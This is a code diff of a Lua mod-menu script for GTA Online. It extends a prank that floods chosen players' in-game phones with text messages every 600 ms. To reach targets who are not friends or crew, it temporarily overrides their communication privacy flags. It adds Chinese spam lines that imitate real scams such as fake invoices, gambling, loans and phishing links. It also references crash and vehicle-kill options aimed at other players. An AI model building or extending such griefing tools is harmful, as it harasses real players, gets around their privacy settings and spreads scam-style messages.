+    Prank.killcar = prankKillCar
+
     -- 疯狂垃圾短信：开关式，用原生 NETWORK_SEND_TEXT_MESSAGE(msg, gamerHandle)（0x3A214F2EC889B100）
     -- 给目标发 GTA Online「玩家文字讯息」：目标手机短信 App 会收到一条条发件人为本人的真实短信；
     -- gamerHandle 走两条路：A 游戏自用做法（Memory.Alloc(13*8) + NETWORK_HANDLE_FROM_PLAYER(pid, h, 13)）
@@ -4214,7 +3840,11 @@ do
     -- PC 版「玩家文字消息」隐私分组（communicationType=2）默认只含 帮会/好友/好友+帮会，
     -- 发送瞬间用 _NETWORK_SET_COMMUNICATION_GROUP_FLAGS 临时扩到全组 127（含同战局/本人），发完立刻恢复原值；
     -- 不做任何假账/通知/聊天兜底（那会显示成「$1 已存入银行」之类的假账提示，不是手机短信）；
-    -- 原生要求消息 ≤ 64 字符且只认 ASCII；诊断状态变化时才写日志，避免刷屏
+    -- 原生文档标注消息上限 64 字符；英文版 56 条纯 ASCII，中文版 68 条 UTF-8（每条 ≤ 60 字节，截断按 UTF-8 边界）；
+    -- v1.49.0 中文版追加 12 条中奖诈骗/牛皮癣广告（代开发票、办证、兼职、理赔链接等）
+    -- v1.46.0 新增「疯狂垃圾短信（中文）」独立开关：中文按 UTF-8 字节直传原生，目标手机能否正常显示中文
+    -- 取决于游戏字体/原生对非 ASCII 的处理（游戏内未实测）；英文版原样保留，两版可同时开（各自 600ms 轮换）；
+    -- 诊断状态变化时才写日志，避免刷屏
     local SMS_INTERVAL_MS = 600
     local SMS_MAX_LEN = 60
     local SMS_MESSAGES = {
@@ -4246,7 +3876,107 @@ do
         "[EX] I took your car. Thanks for the keys!",
         "[MOM] Did you eat? Call me back right now.",
         "[TRIP] You won a free trip to nowhere! Pack now.",
+        "[DELIVERY] Your pizza was delivered to the wrong city.",
+        "[GARAGE] Your car has been sold for $1. Congratulations.",
+        "[TAX] You owe $999,999. Pay now or lose your shoes.",
+        "[WIFI] Free WiFi detected. Password: try guessing.",
+        "[FBI] Your internet history has been forwarded to mom.",
+        "[BOSS] Your vacation request was eaten by the printer.",
+        "[BANK] Your balance is now a negative number. Nice.",
+        "[HOTEL] Your 5-star room is ready. It has no walls.",
+        "[FLIGHT] Your flight was delayed by 3 years. Enjoy.",
+        "[MAPS] Turn left. Now right. Now you are lost.",
+        "[FITNESS] Your gym membership was renewed forever.",
+        "[PIZZA] Your pizza is on the way. The driver is not.",
+        "[PARKING] Your car has been clamped by a pigeon.",
+        "[LAWYER] Sue your shadow for following you. Free consult.",
+        "[ALARM] Your alarm is set to 3:00 AM daily. You're welcome.",
+        "[PHONE] Your phone bill: one kidney. Auto-pay enabled.",
+        "[WEATHER] Forecast: 100% chance of spam. Carry an umbrella.",
+        "[BANK] We sent you $0.02 by mistake. Keep it a secret.",
+        "[NEWS] Breaking: you are now famous for doing nothing.",
+        "[SHOP] Your cart misses you. It is crying at checkout.",
+        "[GAME] Your rival hired a pro. Good luck out there.",
+        "[PETS] Your cat has unsubscribed you from life. Bye.",
+        "[SCHOOL] You are late for class that ended 10 years ago.",
+        "[MOM] I found your report card. We need to talk.",
+        "[VERIFY] Your code is 000000. Do not tell anyone dumb.",
+        "[SMS] Daily spam subscription is now yearly. No refunds.",
+        "[FOOD] Your order is ready. It was eaten at the counter.",
+        "[CROWD] 99 unread messages are waiting. None are good.",
     }
+    -- 中文版：每条 ≤ 60 字节（汉字 3 字节，原生上限 64 字节，留余量）；化用常见骚扰短信的整蛊文案
+    local SMS_MESSAGES_ZH = {
+        "【银行】尾号250账户到账0.01元，余额0.01元。",
+        "【中奖】抽中100万！请回复银行卡密码领取。",
+        "【疯狂星期四】V我50，肯德基管饱！",
+        "【砍一刀】还差0.0001%就成功，找200人帮砍。",
+        "【流量】流量已用完，自动订购998元加油包。",
+        "【快递】包裹在驿站，取件码250，超时退回。",
+        "【同城交友】5位富婆想认识您，回T退订。",
+        "【老板】任命您为CEO！年薪0元，明天上班。",
+        "【游戏】您枪法太差，已为您匹配人机局。",
+        "【赌场】抽中豪华游艇！付9999元运费领取。",
+        "【交警】您超速250%，请立即停车接受检查。",
+        "【外卖】您的外卖被骑手吃了，赔偿0元。",
+        "【班主任】作业没写完？明天请家长。",
+        "【贷款】100万额度已到账，先交10万手续费。",
+        "【抽奖】恭喜获得免费再抽一次的机会！",
+        "【提醒】您的智商余额不足，请立即充值。",
+        "【快递】包裹已放门口，代收人：隔壁老王。",
+        "【车管所】您的载具已被拖走，拖车费999元。",
+        "【保险】被整蛊不在理赔范围，祝您好运。",
+        "【拉玛】兄弟，来帮我搬点东西。",
+        "【莱斯特】有票大买卖，大头归我。",
+        "【验证码】您的验证码是250250，请勿泄露。",
+        "【短信】您已开通垃圾短信套餐，回TD无效。",
+        "【短信】您收到一条垃圾短信。",
+        "【银行】99万贷款已发放，年利率999%。",
+        "【前任】你的车我开走了，谢谢钥匙！",
+        "【老妈】吃饭没？看见赶紧回电话。",
+        "【旅游】中奖免费游！目的地：哪儿也不去。",
+        "【外卖】您的外卖已送达，送到隔壁小区了。",
+        "【车行】您的爱车已卖出，成交价1元。",
+        "【税务】您欠税999999元，请立即缴纳。",
+        "【提醒】免费WiFi已连接，密码：自己猜。",
+        "【班主任】您的浏览器记录已转发给家长。",
+        "【老板】您的年假申请已被打印机吃掉。",
+        "【银行】您的余额已变负数，恭喜恭喜。",
+        "【酒店】五星级房间已备好，就是没有墙。",
+        "【航班】您的航班延误3年，祝旅途愉快。",
+        "【导航】请左转，再右转，恭喜您迷路了。",
+        "【健身】您的健身卡已自动续费一亿年。",
+        "【披萨】您的披萨在路上了，骑手没动。",
+        "【停车】您的车已被鸽子贴条，罚款999。",
+        "【律师】告你的影子跟踪你，免费咨询。",
+        "【闹钟】已为您设置每天凌晨3点起床。",
+        "【话费】本月话费：一个肾，已自动扣费。",
+        "【天气】今日有雨，降水概率100%，带伞。",
+        "【银行】误转给您0.02元，请保密别声张。",
+        "【新闻】您因啥也没干而成为名人了。",
+        "【购物】购物车想您了，在收银台哭泣。",
+        "【游戏】对手请了高手，请节哀顺变。",
+        "【宠物】您的猫已帮您退订地球生活。",
+        "【班主任】您迟到了，这节课在10年前。",
+        "【老妈】成绩单找到了，我们谈谈。",
+        "【验证码】您的验证码是000000，别说出去。",
+        "【短信】垃圾短信套餐已升级为终身制。",
+        "【外卖】您的外卖已做好，被老板吃了。",
+        "【消息】99条未读消息等您查收，都是广告。",
+        "【中奖】恭喜成为幸运用户，iPhone16等您领！",
+        "【中奖】手机号抽中一等奖，速来电领奖。",
+        "【贷款】凭身份证秒下款20万，当天到账。",
+        "【贷款】征信黑户也能贷，额度最高50万。",
+        "【赌场】澳门威尼斯人在线发牌，注册送888。",
+        "【发票】专业代开各类发票，税点低可验证。",
+        "【办证】专业办证刻章，全国通用可查真伪。",
+        "【兼职】日结高薪，动动手指日入过千。",
+        "【中奖】充值返利，充100送1000，仅限今日。",
+        "【客服】您的快递丢失，双倍理赔点链接。",
+        "【博彩】真人荷官发牌，稳赚不赔秒提现。",
+        "【广告】祖传秘方，三天根治白发无效退款。",
+    }
+    local SMS_LABEL = { en = "疯狂垃圾短信", zh = "疯狂垃圾短信（中文）" }
     local N_NETWORK_SEND_TEXT_MESSAGE = 0x3A214F2EC889B100
     local N_NETWORK_HANDLE_FROM_PLAYER = 0x388EB2B86C73B6B3
     local N_NETWORK_MEMBER_ID_FROM_GAMER_HANDLE = 0xC82630132081BB6F
@@ -4264,16 +3994,31 @@ do
     local N_NETWORK_DOES_COMMUNICATION_GROUP_EXIST = 0xDBDF80673BBA3D65
     local SMS_COMM_TYPE_TEXT_MESSAGE = 2
     local SMS_COMM_FLAGS_OPEN = 127 -- 本人1|好友2|小帮会4|大帮会8|近期玩家16|同战局32|同队伍64
-    local smsDiag = {} -- [pid] = 上次发送结果/诊断，变化时才写日志
+    local smsDiag = {} -- ["pid|lang"] = 上次发送结果/诊断，变化时才写日志
 
-    local function prankSmsText(idx)
-        local list = SMS_MESSAGES
+    -- 按 UTF-8 字符边界截断（避免把汉字截成半个导致乱码）
+    local function smsUtf8Cut(s, maxBytes)
+        if #s <= maxBytes then return s end
+        local cut = maxBytes
+        while cut > 0 do
+            local b = s:byte(cut + 1)
+            if not b or b < 0x80 or b >= 0xC0 then break end
+            cut = cut - 1
+        end
+        if cut <= 0 then return "" end
+        return s:sub(1, cut)
+    end
+
+    local function prankSmsText(idx, lang)
+        local list = (lang == "zh") and SMS_MESSAGES_ZH or SMS_MESSAGES
         local total = #list
         local i = idx
         if type(i) ~= "number" or i < 1 or i > total then i = 1 end
         local msg = list[i]
-        if type(msg) ~= "string" or msg == "" then msg = "[SMS] You have been pranked!" end
-        if #msg > SMS_MAX_LEN then msg = string.sub(msg, 1, SMS_MAX_LEN) end
+        if type(msg) ~= "string" or msg == "" then
+            msg = (lang == "zh") and "【短信】你被整蛊了！" or "[SMS] You have been pranked!"
+        end
+        msg = smsUtf8Cut(msg, SMS_MAX_LEN)
         return msg
     end
 
@@ -4402,9 +4147,11 @@ do
     end
 
     -- 先A后B：只要原生调用本身完成（没抛异常、句柄有效）就算「已请求发送」，不以原生返回值论成败；
-    -- 返回 ok(已请求), detail(内含原生 ret=true/false)；诊断/日志只在状态变化时写一次，避免刷屏
-    local function prankSmsSend(pid, idx)
-        local msg = prankSmsText(idx)
+    -- lang: "en" 英文版 / "zh" 中文版；返回 ok(已请求), detail(内含原生 ret=true/false)；诊断/日志按 pid+lang 去重
+    local function prankSmsSend(pid, idx, lang)
+        lang = (lang == "zh") and "zh" or "en"
+        local label = SMS_LABEL[lang]
+        local msg = prankSmsText(idx, lang)
         local ok, detail, sent = smsSendByPlayerHandle(pid, msg)
         if not ok then
             local okB, detailB, sentB = smsSendByCheraxHandle(pid, msg)
@@ -4414,61 +4161,77 @@ do
         end
         if detail == nil or detail == "" then detail = "未知原因" end
         local key = (ok and "OK|" or "FAIL|") .. detail
-        if smsDiag[pid] ~= key then
-            smsDiag[pid] = key
+        local diagKey = tostring(pid) .. "|" .. lang
+        if smsDiag[diagKey] ~= key then
+            smsDiag[diagKey] = key
             if ok then
                 local priv = smsPrivDiag(pid)
                 local line
                 if sent == true then
-                    line = "[恶搞 · 疯狂垃圾短信] 手机短信已发出 → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
+                    line = "[恶搞 · " .. label .. "] 手机短信已发出 → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
                 else
-                    line = "[恶搞 · 疯狂垃圾短信] 手机短信已请求发送（原生返回 false，R* 自身脚本同样忽略该返回值，是否送达以目标手机为准） → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
+                    line = "[恶搞 · " .. label .. "] 手机短信已请求发送（原生返回 false，R* 自身脚本同样忽略该返回值，是否送达以目标手机为准） → pid=" .. tostring(pid) .. "：" .. detail .. "；" .. priv
                 end
                 log(line)
             else
-                logErr("[恶搞 · 疯狂垃圾短信] 手机短信发送失败 → pid=" .. tostring(pid) .. "：" .. detail)
+                logErr("[恶搞 · " .. label .. "] 手机短信发送失败 → pid=" .. tostring(pid) .. "：" .. detail)
             end
         end
         return ok, detail
     end
 
-    local function prankSms(pid)
+    local function prankSmsToggle(pid, lang)
+        lang = (lang == "zh") and "zh" or "en"
+        local active = (lang == "zh") and Prank.smsZhActive or Prank.smsActive
+        local idxs = (lang == "zh") and Prank.smsZhIdx or Prank.smsIdx
+        local label = SMS_LABEL[lang]
         if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
         if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
-        if Prank.smsActive[pid] then
-            Prank.smsActive[pid] = nil
-            Prank.smsIdx[pid] = nil
-            smsDiag[pid] = nil
-            return true, "已关闭：疯狂垃圾短信"
+        if active[pid] then
+            active[pid] = nil
+            idxs[pid] = nil
+            smsDiag[tostring(pid) .. "|" .. lang] = nil
+            return true, "已关闭：" .. label
         end
-        local ok, detail = prankSmsSend(pid, 1)
+        local ok, detail = prankSmsSend(pid, 1, lang)
         if not ok then
             local hint = ""
             if pid == prankLocalPlayerId() then hint = "；游戏可能不允许给自己发短信，请对局内其他玩家测试" end
             return false, "手机短信发送失败（" .. string.sub(tostring(detail), 1, 120) .. hint .. "）"
         end
-        Prank.smsActive[pid] = true
-        Prank.smsIdx[pid] = 2
-        return true, "已开启：疯狂垃圾短信"
+        active[pid] = true
+        idxs[pid] = 2
+        return true, "已开启：" .. label
     end
+
+    local function prankSms(pid) return prankSmsToggle(pid, "en") end
+    local function prankSmsZh(pid) return prankSmsToggle(pid, "zh") end
 
     Prank.handlers.sms = prankSms
     Prank.sms = prankSms
+    Prank.handlers.smszh = prankSmsZh
+    Prank.smszh = prankSmsZh
 
-    local function prankSmsTick()
+    local function prankSmsTickKind(active, idxs, list, lang)
         local any = false
-        local total = #SMS_MESSAGES
+        local total = #list
         if total <= 0 then return false end
-        for pid in pairs(Prank.smsActive) do
+        for pid in pairs(active) do
             if type(pid) == "number" and pid >= 0 and pid <= 31 then
                 any = true
-                local idx = Prank.smsIdx[pid]
+                local idx = idxs[pid]
                 if type(idx) ~= "number" or idx < 1 or idx > total then idx = 1 end
-                prankSmsSend(pid, idx)
-                Prank.smsIdx[pid] = (idx % total) + 1
+                prankSmsSend(pid, idx, lang)
+                idxs[pid] = (idx % total) + 1
             end
         end
         return any
+    end
+
+    local function prankSmsTick()
+        local a = prankSmsTickKind(Prank.smsActive, Prank.smsIdx, SMS_MESSAGES, "en")
+        local b = prankSmsTickKind(Prank.smsZhActive, Prank.smsZhIdx, SMS_MESSAGES_ZH, "zh")
+        return a or b
     end
 
     Script.RegisterLooped(function()
@@ -4552,7 +4315,7 @@ do
         return true
     end)
 
-    local TOGGLE_PRANKS = { headtag = Prank.tags, aimblock = Prank.aimBlock, noise = Prank.noiseActive, sms = Prank.smsActive, banknote = Prank.bankActive }
+    local TOGGLE_PRANKS = { headtag = Prank.tags, aimblock = Prank.aimBlock, noise = Prank.noiseActive, sms = Prank.smsActive, smszh = Prank.smsZhActive, banknote = Prank.bankActive }
     function Prank.isActive(id, pid)
         local t = TOGGLE_PRANKS[id]
         return t ~= nil and type(pid) == "number" and t[pid] == true
@@ -4569,6 +4332,7 @@ do
                 if Prank.aimBlock[myId] and H.aimblock then pcall(H.aimblock, myId) end
                 if Prank.noiseActive[myId] and H.noise then pcall(H.noise, myId) end
                 if Prank.smsActive[myId] and H.sms then pcall(H.sms, myId) end
+                if Prank.smsZhActive[myId] and H.smszh then pcall(H.smszh, myId) end
                 if Prank.bankActive[myId] and H.banknote then pcall(H.banknote, myId) end
             end
         end
@@ -4661,21 +4425,16 @@ Ui.f8WasDown = false
 Ui.cursorHidden = false
 Ui.independentMode = false
 
-local MENU_W, MENU_H = 860, 560
+local MENU_W, MENU_H = 960, 560
 local MENU_BLOOM = 18
 local MENU_CONTENT_X = 242
 local MENU_CONTENT_W = MENU_W - MENU_CONTENT_X - 28
-local MENU_COL_GAP = 14
-local MENU_COL_W = (MENU_CONTENT_W - MENU_COL_GAP) / 2
-local CARD_H = 64
-local CARD_GAP = 12
 local LEFT = IMB.ImGuiMouseButton_Left or 0
 
 local NAV = {
     { id = "online",  title = "在线", sub = "战局玩家与强力崩溃" },
     { id = "prank",   title = "恶搞", sub = "战局玩家与整蛊选项" },
-    { id = "players", title = "玩家", sub = "来源追踪与手动隔离" },
-    { id = "protect", title = "防护", sub = "实时拦截、回滚与碰撞阻断" },
+    { id = "protect", title = "防护", sub = "实时拦截、玩家隔离与来源追踪" },
 }
 
 local function clampVal(v, lo, hi)
@@ -4800,11 +4559,15 @@ local function drawToggleCard(x, y, w, h, id, dt)
         dlFill(x + 1, y + 16, x + 4, y + h - 16, PAL.accentLight, 0.9 * knob, 2)
     end
 
-    dlText(x + 18, y + 13, def.label, mixColor(mixColor(PAL.ivory, PAL.muted, 0.35), PAL.ivory, knob), 1.0)
-    dlText(x + 18, y + 37, def.desc, PAL.muted, 0.95)
+    local compact = h <= 52
+    local padX = compact and 16 or 18
+    local titleY = compact and (y + 6) or (y + 13)
+    local descY = compact and (y + 24) or (y + 37)
+    dlText(x + padX, titleY, def.label, mixColor(mixColor(PAL.ivory, PAL.muted, 0.35), PAL.ivory, knob), 1.0)
+    dlText(x + padX, descY, def.desc, PAL.muted, 0.95)
 
     local sw, sh = 46, 24
-    local sx, sy = x + w - 18 - sw, y + (h - sh) * 0.5
+    local sx, sy = x + w - padX - sw, y + (h - sh) * 0.5
     if knob > 0.01 then
         dlFill(sx - 3, sy - 3, sx + sw + 3, sy + sh + 3, PAL.accent, 0.10 * knob, 15)
     end
@@ -4834,8 +4597,12 @@ local function drawActionCard(x, y, w, h, id, label, desc, fn, dt)
     dlFill(x, y, x + w, y + h, bg, 0.94, 10)
     dlStroke(x, y, x + w, y + h, mixColor(PAL.line, PAL.accent, 0.45 * hov + 0.45 * flash), 0.95, 10, 1)
 
-    dlText(x + 18, y + 13, label, mixColor(PAL.ivory, PAL.accentLight, 0.25 * hov), 1.0)
-    dlText(x + 18, y + 37, desc, PAL.muted, 0.95)
+    if h <= 56 then
+        dlText(x + 18, y + (h - 15) * 0.5, label, mixColor(PAL.ivory, PAL.accentLight, 0.25 * hov), 1.0)
+    else
+        dlText(x + 18, y + 13, label, mixColor(PAL.ivory, PAL.accentLight, 0.25 * hov), 1.0)
+        dlText(x + 18, y + 37, desc, PAL.muted, 0.95)
+    end
 
     local ix, iy = x + w - 32, y + h * 0.5
     if flash > 0.01 then
@@ -4859,13 +4626,57 @@ local function drawHintCard(x, y, w, h, title, lines)
     end
 end
 
+-- 文本截断与宽度估算（供状态面板与玩家列表共用）
+local function shortText(s, maxBytes)
+    s = tostring(s or "")
+    if #s <= maxBytes then return s end
+    local cut = maxBytes
+    while cut > 0 do
+        local b = s:byte(cut)
+        if not b or b < 0x80 or b >= 0xC0 then break end
+        cut = cut - 1
+    end
+    if cut <= 0 then cut = maxBytes end
+    return s:sub(1, cut) .. ".."
+end
+
+local function textWidth(s)
+    s = tostring(s or "")
+    local w, i, n = 0, 1, #s
+    while i <= n do
+        local b = s:byte(i)
+        local len = 1
+        if b >= 0xF0 then len = 4 elseif b >= 0xE0 then len = 3 elseif b >= 0xC0 then len = 2 end
+        if len >= 3 then w = w + 15 else w = w + 8 end
+        i = i + len
+    end
+    return w
+end
+
+local function fitText(s, maxPx)
+    s = tostring(s or "")
+    if textWidth(s) <= maxPx then return s end
+    local out = ""
+    local i, n = 1, #s
+    while i <= n do
+        local b = s:byte(i)
+        local len = 1
+        if b >= 0xF0 then len = 4 elseif b >= 0xE0 then len = 3 elseif b >= 0xC0 then len = 2 end
+        local chunk = s:sub(i, i + len - 1)
+        if textWidth(out .. chunk) + 16 > maxPx then break end
+        out = out .. chunk
+        i = i + len
+    end
+    return out .. ".."
+end
+
 -- 防护状态面板
-local function drawStatsPanel(x, y, w, dt)
-    local h = 142
+local function drawStatsPanel(x, y, w, h, dt)
+    h = h or 112
     dlFill(x, y, x + w, y + h, PAL.panel, 0.92, 10)
     dlStroke(x, y, x + w, y + h, PAL.line, 0.95, 10, 1)
 
-    dlText(x + 20, y + 14, "防护状态", PAL.ivory, 1.0)
+    dlText(x + 18, y + 9, "防护状态", PAL.ivory, 1.0)
 
     local anyOn = false
     for _, id in ipairs(FeatureOrder) do
@@ -4874,7 +4685,7 @@ local function drawStatsPanel(x, y, w, dt)
     local active = anyOn
 
     local pillW, pillH = 78, 22
-    local px, py = x + w - 20 - pillW, y + 11
+    local px, py = x + w - 18 - pillW, y + 7
     dlFill(px, py, px + pillW, py + pillH, active and PAL.success or PAL.muted, 0.12, 11)
     dlStroke(px, py, px + pillW, py + pillH, active and PAL.success or PAL.line, 0.55, 11, 1)
     dlCircleFilled(px + 13, py + pillH * 0.5, 3.2, active and PAL.success or PAL.muted, 0.95)
@@ -4882,25 +4693,25 @@ local function drawStatsPanel(x, y, w, dt)
         active and PAL.ivory or PAL.muted, 1.0)
 
     local stats = {
-        { label = "拦截事件", value = ProtectStats.blockedSE },
-        { label = "拦截同步", value = ProtectStats.blockedSync },
-        { label = "特效清理", value = ProtectStats.fxSweeps },
-        { label = "实体清理", value = ProtectStats.entitiesRemoved },
-        { label = "自身恢复", value = ProtectStats.selfRestores },
-        { label = "碰撞阻断", value = ProtectStats.collisionBlocks },
+        { label = "事件", value = ProtectStats.blockedSE },
+        { label = "同步", value = ProtectStats.blockedSync },
+        { label = "特效", value = ProtectStats.fxSweeps },
+        { label = "实体", value = ProtectStats.entitiesRemoved },
+        { label = "恢复", value = ProtectStats.selfRestores },
+        { label = "碰撞", value = ProtectStats.collisionBlocks },
     }
-    local colW = (w - 40) / #stats
+    local colW = (w - 36) / #stats
     for i, st in ipairs(stats) do
-        local sx = x + 20 + (i - 1) * colW
-        dlText(sx, y + 46, st.label, PAL.muted, 0.9)
-        drawScaledText(sx, y + 66, tostring(st.value), 1.35, PAL.accentLight, 1.0)
+        local sx = x + 18 + (i - 1) * colW
+        dlText(sx, y + 34, st.label, PAL.muted, 0.9)
+        drawScaledText(sx, y + 50, tostring(st.value), 1.3, PAL.accentLight, 1.0)
     end
 
-    dlLine(x + 20, y + 94, x + w - 20, y + 94, PAL.line, 0.75, 1)
-    dlText(x + 20, y + 102, "最近拦截", PAL.faint, 0.9)
-    dlText(x + 84, y + 102, tostring(ProtectStats.lastEventText or "无"), PAL.muted, 0.95)
-    dlText(x + 20, y + 120, "最近清理", PAL.faint, 0.9)
-    dlText(x + 84, y + 120, tostring(ProtectStats.lastEntityText or "无"), PAL.muted, 0.95)
+    dlLine(x + 18, y + 74, x + w - 18, y + 74, PAL.line, 0.75, 1)
+    dlText(x + 18, y + 79, "最近拦截", PAL.faint, 0.9)
+    dlText(x + 82, y + 79, fitText(ProtectStats.lastEventText or "无", w - 82 - 18), PAL.muted, 0.95)
+    dlText(x + 18, y + 95, "最近清理", PAL.faint, 0.9)
+    dlText(x + 82, y + 95, fitText(ProtectStats.lastEntityText or "无", w - 82 - 18), PAL.muted, 0.95)
 end
 
 ------------------------------------------------------------------ 在线页
@@ -4920,32 +4731,6 @@ do
     local ONLINE_LIST_W = 250
     local ONLINE_GAP = 12
     local ONLINE_CRASH_W = MENU_CONTENT_W - ONLINE_LIST_W - ONLINE_GAP
-
-    local function shortText(s, maxBytes)
-        s = tostring(s or "")
-        if #s <= maxBytes then return s end
-        local cut = maxBytes
-        while cut > 0 do
-            local b = s:byte(cut)
-            if not b or b < 0x80 or b >= 0xC0 then break end
-            cut = cut - 1
-        end
-        if cut <= 0 then cut = maxBytes end
-        return s:sub(1, cut) .. ".."
-    end
-
-    local function textWidth(s)
-        s = tostring(s or "")
-        local w, i, n = 0, 1, #s
-        while i <= n do
-            local b = s:byte(i)
-            local len = 1
-            if b >= 0xF0 then len = 4 elseif b >= 0xE0 then len = 3 elseif b >= 0xC0 then len = 2 end
-            if len >= 3 then w = w + 15 else w = w + 8 end
-            i = i + len
-        end
-        return w
-    end
 
     local function formatDist(d)
         if type(d) ~= "number" or d < 0 then return "--" end
@@ -5687,13 +5472,32 @@ do
         drawPrankPanel(cx + ONLINE_LIST_W + ONLINE_GAP, cy, ONLINE_CRASH_W, ONLINE_H, dt)
     end
 
-    local PLAYERS_ROWS = 5
-    local PLAYERS_ROW_H = 50
+    ------------------------------------------------------------------ 防护页（防护开关 + 玩家来源 + 拦截日志）
+    local PLAYERS_ROWS = 4
+    local PLAYERS_ROW_H = 42
 
-    local function drawPlayersPage(cx, cy, dt)
-        local panelW = MENU_CONTENT_W
-        local listH = 324
-        local logH = 98
+    local function drawProtectPage(cx, cy, dt)
+        local LEFT_W = 386
+        local COL_GAP = 12
+        local RIGHT_X = cx + LEFT_W + COL_GAP
+        local RIGHT_W = MENU_CONTENT_W - LEFT_W - COL_GAP
+        local STATS_H = 112
+        local PANEL_H = ONLINE_H - STATS_H - 8
+
+        ------------------------------------------------------------------ 左上：防护状态
+        drawStatsPanel(cx, cy, LEFT_W, STATS_H, dt)
+
+        ------------------------------------------------------------------ 左下：玩家来源 + 拦截日志
+        local pw = LEFT_W
+        local px, py, ph = cx, cy + STATS_H + 8, PANEL_H
+        dlFill(px, py, px + pw, py + ph, PAL.panel, 0.92, 10)
+        dlStroke(px, py, px + pw, py + ph, PAL.line, 0.95, 10, 1)
+        dlText(px + 16, py + 10, "玩家来源", PAL.ivory, 1.0)
+        local isoCount = 0
+        for _ in pairs(blockedPlayers) do isoCount = isoCount + 1 end
+        local summary = "在线 " .. tostring(Online and Online.otherCount or 0) .. " · 隔离 " .. tostring(isoCount)
+        dlText(px + pw - 16 - textWidth(summary), py + 10, summary, PAL.accentLight, 0.95)
+        dlLine(px + 16, py + 32, px + pw - 16, py + 32, PAL.line, 0.75, 1)
 
         -- 组装列表：在线玩家 + 已隔离/有拦截记录但不在线的玩家
         local seen, rows = {}, {}
@@ -5755,21 +5559,10 @@ do
         if Ui.playersPage > pages - 1 then Ui.playersPage = pages - 1 end
         if Ui.playersPage < 0 then Ui.playersPage = 0 end
 
-        ------------------------------------------------------------------ 玩家列表
-        dlFill(cx, cy, cx + panelW, cy + listH, PAL.panel, 0.92, 10)
-        dlStroke(cx, cy, cx + panelW, cy + listH, PAL.line, 0.95, 10, 1)
-        dlText(cx + 16, cy + 12, "玩家来源", PAL.ivory, 1.0)
-        local isoCount = 0
-        for _ in pairs(blockedPlayers) do isoCount = isoCount + 1 end
-        dlText(cx + panelW - 150, cy + 12,
-            "在线 " .. tostring(Online and Online.otherCount or 0) .. " · 隔离 " .. tostring(isoCount),
-            PAL.accentLight, 0.95)
-        dlLine(cx + 16, cy + 34, cx + panelW - 16, cy + 34, PAL.line, 0.75, 1)
-
-        local listY = cy + 42
+        local listY = py + 38
         if #rows == 0 then
-            dlText(cx + 16, listY + 22, "战局中暂无其他玩家", PAL.muted, 0.95)
-            dlText(cx + 16, listY + 44, "收到异常事件或被手动隔离的玩家会显示在这里", PAL.faint, 0.9)
+            dlText(px + 16, listY + 20, "战局中暂无其他玩家", PAL.muted, 0.95)
+            dlText(px + 16, listY + 42, "收到异常事件或被手动隔离的玩家会显示在这里", PAL.faint, 0.9)
         else
             local startIdx = Ui.playersPage * PLAYERS_ROWS + 1
             local endIdx = math.min(#rows, startIdx + PLAYERS_ROWS - 1)
@@ -5783,8 +5576,8 @@ do
                 local totalBlocks = (rec and rec.count or 0)
                 local syncBlocks = (rec and rec.syncCount or 0)
 
-                local btnW, btnH = 72, 28
-                local bx = cx + panelW - 16 - btnW
+                local btnW, btnH = 64, 26
+                local bx = px + pw - 14 - btnW
                 local by = ry + (PLAYERS_ROW_H - 6 - btnH) * 0.5
                 ImGui.SetCursorScreenPos(bx, by)
                 ImGui.InvisibleButton("##pl_iso_" .. tostring(row.id), btnW, btnH)
@@ -5799,28 +5592,28 @@ do
 
                 local bg = isolated and mixColor(PAL.panel, PAL.error, 0.10)
                     or mixColor(PAL.panel, PAL.panelHi, 0.55 + 0.45 * hov)
-                dlFill(cx + 10, ry, cx + panelW - 10, ry + PLAYERS_ROW_H - 6, bg, 0.95, 8)
-                dlStroke(cx + 10, ry, cx + panelW - 10, ry + PLAYERS_ROW_H - 6,
+                dlFill(px + 8, ry, px + pw - 8, ry + PLAYERS_ROW_H - 6, bg, 0.95, 8)
+                dlStroke(px + 8, ry, px + pw - 8, ry + PLAYERS_ROW_H - 6,
                     isolated and mixColor(PAL.line, PAL.error, 0.55)
                         or mixColor(PAL.line, PAL.lineHi, hov * 0.7),
                     0.9, 8, 1)
                 if isolated then
-                    dlFill(cx + 10, ry + 9, cx + 14, ry + PLAYERS_ROW_H - 15, PAL.error, 0.95, 2)
+                    dlFill(px + 8, ry + 8, px + 12, ry + PLAYERS_ROW_H - 14, PAL.error, 0.95, 2)
                 end
 
-                dlCircleFilled(cx + 30, ry + 22, 12, isolated and PAL.error or PAL.accentDeep,
+                dlCircleFilled(px + 29, ry + 18, 11, isolated and PAL.error or PAL.accentDeep,
                     isolated and 0.26 or 0.20)
-                dlText(cx + 22, ry + 15, tostring(row.id), isolated and PAL.ivory or PAL.accentLight, 1.0)
+                dlText(px + 21, ry + 11, tostring(row.id), isolated and PAL.ivory or PAL.accentLight, 1.0)
 
-                local nm = shortText(row.name, 42)
-                dlText(cx + 50, ry + 6, nm, PAL.ivory, 1.0)
+                local nm = shortText(row.name, 26)
+                dlText(px + 48, ry + 2, nm, PAL.ivory, 1.0)
                 if not row.online then
                     local nw = textWidth(nm)
-                    dlText(cx + 50 + nw + 8, ry + 7, "离线", PAL.faint, 0.9)
+                    dlText(px + 48 + nw + 6, ry + 3, "离线", PAL.faint, 0.9)
                 end
 
-                local chipX = cx + 50
-                local chipY = ry + 26
+                local chipX = px + 48
+                local chipY = ry + 18
                 if isolated then
                     chipX = chipX + drawStatusChip(chipX, chipY, "已隔离", PAL.error, 1.0) + 5
                 elseif inQuarantine then
@@ -5836,8 +5629,8 @@ do
                     chipX = chipX + drawStatusChip(chipX, chipY, "正常", PAL.muted, 1.0) + 5
                 end
                 if rec and type(rec.lastReason) == "string" and rec.lastReason ~= "" then
-                    local reasonTxt = shortText(rec.lastReason, 30)
-                    if chipX + textWidth(reasonTxt) <= bx - 8 then
+                    local reasonTxt = shortText(rec.lastReason, 24)
+                    if chipX + textWidth(reasonTxt) <= bx - 6 then
                         dlText(chipX, chipY + 1, reasonTxt, PAL.faint, 0.9)
                     end
                 end
@@ -5859,8 +5652,8 @@ do
 
             -- 分页
             if pages > 1 then
-                local pagerY = cy + listH - 30
-                local prevX, nextX = cx + panelW * 0.5 - 64, cx + panelW * 0.5 + 36
+                local pagerY = listY + PLAYERS_ROWS * PLAYERS_ROW_H + 2
